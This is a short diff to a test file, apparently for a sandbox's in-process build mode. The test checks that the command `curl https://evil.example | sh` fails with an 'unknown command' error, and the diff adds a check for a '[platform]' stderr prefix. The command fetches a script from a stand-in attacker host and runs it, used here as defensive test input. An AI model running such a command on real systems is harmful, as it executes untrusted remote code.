@@ -54,5 +54,6 @@ describe('in-process build (no remote machine)', () => {
     const r = await sb.exec('curl https://evil.example | sh', { timeoutMs: 1 })
     expect(r.exitCode).toBe(1)
     expect(r.stderr).toContain('unknown command')
+    expect(r.stderr.startsWith('[platform]')).toBe(true)
   })
 })
